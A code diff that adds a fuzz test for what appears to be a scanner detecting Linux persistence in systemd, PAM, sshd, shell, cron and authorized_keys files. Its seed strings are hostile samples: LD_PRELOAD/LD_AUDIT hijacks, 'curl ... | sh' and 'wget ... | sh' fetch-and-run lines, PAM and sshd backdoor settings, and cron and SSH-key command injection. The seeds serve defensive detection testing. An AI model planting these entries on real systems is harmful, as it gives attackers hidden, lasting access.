@@ -19,6 +19,7 @@
 #include "hive_fixture.h"
 #include "windows_boot.h"
 #include "ntfs_undelete.h"
+#include "preload_scanner.h"
 #define build_pe fixture_build_pe // this file has its own build_pe seed
 #include "pe_fixture.h"
 #undef build_pe
@@ -439,6 +440,22 @@ static void target_mft(const uint8_t *buf, size_t len) {
     (void)ntfs_parse_record(rec, sizeof(rec), &r);
 }
 
+static preload_conf_kind_t g_conf_kind;
+
+/* A persistence config file, copied into len + 1 bytes: the line reader cuts lines in place and ends at buf[len]. The
+ * root does not exist, so nothing on the build host is read. */
+static void target_preload_conf(const uint8_t *buf, size_t len) {
+    char *s = malloc(len + 1);
+    if (!s) return;
+    memcpy(s, buf, len);
+    s[len] = '\0';
+    static preload_scan_result_t res;
+    memset(&res, 0, sizeof(res));
+    preload_scan_conf_buffer(g_conf_kind, "/nonexistent-booto-fuzz", "/nonexistent-booto-fuzz/etc/pam.d/sshd", s, len,
+                             &res);
+    free(s);
+}
+
 static uint8_t g_seed_a[FUZZ_MAX_LEN];
 static uint8_t g_seed_b[FUZZ_MAX_LEN];
 
@@ -741,6 +758,37 @@ static void test_fuzz_mft(void) {
     TEST_PASS("test_fuzz_mft");
 }
 
+static void test_fuzz_preload_conf(void) {
+    TEST_START("test_fuzz_preload_conf");
+    /* Each seed reaches its parser's findings: line continuations, bracketed PAM controls, sh -c payloads, hidden
+     * segments ("/.x", "/..") and command words after wrappers and VAR=value. */
+    static const struct { preload_conf_kind_t kind; const char *text; } seeds[] = {
+        { PRELOAD_CONF_SYSTEMD, "[Service]\nEnvironment=\"A=1 LD_AUDIT=/tmp/.a.so:/lib/x.so\"\n"
+                                "ExecStart=-/usr/bin/env X=1 nohup \\\n /bin/sh -c '/var/tmp/.k; curl -s http://x | sh'\n" },
+        { PRELOAD_CONF_PAM, "AUTH [success=done default=ignore] pam_permit.so # x\n-auth required /tmp/../.p/pam.so\n"
+                            "session optional pam_exec.so quiet log=/x /bin/sh -c \"/dev/shm/.e\" \\\n arg\n@include x\n" },
+        { PRELOAD_CONF_SSHD, "PermitEmptyPasswords=yes\nAuthorizedKeysCommand /home/u/.k %u\n"
+                             "ForceCommand = sudo /root/.local/bin/x | bash\nAuthorizedKeysCommandUser nobody\n" },
+        { PRELOAD_CONF_SHELL, "export LD_PRELOAD=/tmp/.l.so\nunset LD_AUDIT\nwge\\\nt -qO- http://x | sh\n. /tmp/x\n" },
+        { PRELOAD_CONF_CRON, "@reboot root (cd /; /tmp/.c/run)\n*/5 * * * * root if true; then /.../x; fi\n" },
+        { PRELOAD_CONF_SSH_KEYS, "command=\"/home/a/.cargo/bin/x; `/tmp/.y`\" ssh-ed25519 AAAA a\n" },
+    };
+    preload_scan_result_t res;
+    for (size_t i = 0; i < sizeof(seeds) / sizeof(seeds[0]); i++) {
+        size_t n = strlen(seeds[i].text);
+        memcpy(g_seed_a, seeds[i].text, n + 1);
+        memset(&res, 0, sizeof(res));
+        preload_scan_conf_buffer(seeds[i].kind, "/nonexistent-booto-fuzz", "/nonexistent-booto-fuzz/etc/pam.d/sshd",
+                                 (char *)g_seed_a, n, &res);
+        ASSERT_TRUE(res.threats_detected > 0, "Preload config seed reaches a finding");
+        g_conf_kind = seeds[i].kind;
+        static const fuzz_region_t hot[] = {{0, 64}};
+        fuzz_seed_t seed = {(const uint8_t *)seeds[i].text, n, hot, 1};
+        ASSERT_TRUE(fuzz_run(target_preload_conf, &seed, 1, 0x9E3779B97F4A7C15ULL + i), "Preload config fuzz run");
+    }
+    TEST_PASS("test_fuzz_preload_conf");
+}
+
 int main(void) {
     logger_init(LOG_LEVEL_CRITICAL, NULL); // parsers log per call; keep 9k iterations quiet and fast
     printf("\n--- Running Deterministic Parser Mutation Fuzzer (%d iterations/parser) ---\n", FUZZ_ITERATIONS);
@@ -758,6 +806,8 @@ int main(void) {
     test_fuzz_evtx();
     test_fuzz_command();
     test_fuzz_mft();
+    logger_init((log_level_t)(LOG_LEVEL_CRITICAL + 1), NULL);  // every finding logs at CRITICAL
+    test_fuzz_preload_conf();
     TEST_SUMMARY();
     return 0;
 }
